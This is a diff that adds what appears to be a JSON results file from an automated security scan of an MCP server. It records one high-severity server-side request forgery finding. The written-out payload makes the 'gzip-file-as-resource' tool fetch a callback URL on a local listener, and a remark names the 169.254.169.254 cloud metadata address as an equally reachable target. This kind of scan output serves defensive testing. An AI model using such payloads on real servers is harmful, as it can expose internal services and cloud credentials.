@@ -1,0 +1,118 @@
+{
+  "target": "R4-everything",
+  "passed": false,
+  "highest_severity": "HIGH",
+  "summary": {
+    "total_scenarios": 1,
+    "vulnerabilities": 1
+  },
+  "findings": [
+    {
+      "attack_id": "mcp-ssrf",
+      "attack_name": "Server-Side Request Forgery",
+      "scenario_label": "mcp-ssrf:gzip-file-as-resource",
+      "vector": null,
+      "tool": "gzip-file-as-resource",
+      "category": {
+        "key": "mcp_ssrf",
+        "title": "Server-Side Request Forgery",
+        "owasp_id": null,
+        "owasp_label": "Server-Side Request Forgery (not MCP-specific \u2014 see category description)",
+        "owasp_verified": true,
+        "nist_refs": [
+          "NIST AI 100-2 (Adversarial ML taxonomy, Mar 2025 agent update): Excessive Agency"
+        ]
+      },
+      "success": true,
+      "severity": "HIGH",
+      "confidence": 0.98,
+      "rationale": "The tool issued an outbound request to an attacker-chosen URL with no allow-listing \u2014 SSRF (a real request reached our loopback oracle).",
+      "evidence": [
+        "Payload: data='http://127.0.0.1:34347/RCXc80e1e2f08fda5e5253335d12837e4fc'",
+        "The MCP server made a live request to our callback (token RCXc80e1e2f08fda5e5253335d12837e4fc received) \u2014 it would equally reach http://169.254.169.254/ cloud metadata."
+      ],
+      "tool_calls": [
+        {
+          "name": "gzip-file-as-resource",
+          "arguments": {
+            "data": "http://127.0.0.1:34347/RCXc80e1e2f08fda5e5253335d12837e4fc"
+          },
+          "output": "(callback hit)"
+        }
+      ],
+      "witness": {
+        "version": 1,
+        "tool": {
+          "name": "gzip-file-as-resource",
+          "schema_sha256": "0e511013db9be6f8d43186381730efa4be4748416b603cc0bae1474cb6bc945d"
+        },
+        "sigma": {
+          "target_path": [
+            "data"
+          ],
+          "arguments": {
+            "data": "http://127.0.0.1:34347/RCXc80e1e2f08fda5e5253335d12837e4fc"
+          }
+        },
+        "payload": {
+          "class": "ssrf",
+          "text": "http://127.0.0.1:34347/RCXc80e1e2f08fda5e5253335d12837e4fc"
+        },
+        "trace": [
+          {
+            "dir": "out",
+            "t": 239.544319,
+            "msg": {
+              "jsonrpc": "2.0",
+              "id": 71,
+              "method": "tools/call",
+              "params": {
+                "name": "gzip-file-as-resource",
+                "arguments": {
+                  "data": "http://127.0.0.1:34347/RCXc80e1e2f08fda5e5253335d12837e4fc"
+                }
+              }
+            }
+          },
+          {
+            "dir": "in",
+            "t": 239.554892,
+            "msg": {
+              "result": {
+                "content": [
+                  {
+                    "name": "README.md.gz",
+                    "uri": "demo://resource/session/README.md.gz",
+                    "mimeType": "application/gzip",
+                    "type": "resource_link"
+                  }
+                ]
+              },
+              "jsonrpc": "2.0",
+              "id": 71
+            }
+          }
+        ],
+        "oracle": {
+          "type": "oob",
+          "soundness": "deterministic",
+          "expect_path": "RCXc80e1e2f08fda5e5253335d12837e4fc",
+          "hits": [
+            {
+              "path": "RCXc80e1e2f08fda5e5253335d12837e4fc",
+              "peer": "127.0.0.1:37754",
+              "t": 1795730127.639444,
+              "receipt": "4d5b0574e4b5a6a0f7ee3a7b6dc79c7584f01cfce1d0e7a5e3aa5cadce0249e9"
+            }
+          ],
+          "receipt_key": "9a0ccdc162c52a74edd8b24a4b73f7f0fd8827bbba68b209465f2ba642760a15",
+          "listener": {
+            "host": "127.0.0.1",
+            "port": 34347
+          }
+        },
+        "session_sha256": "eb6a2ded41df1481977d20261ba320a9869d4c720688139bbb65fb17e0d8f3a2"
+      }
+    }
+  ]
+}
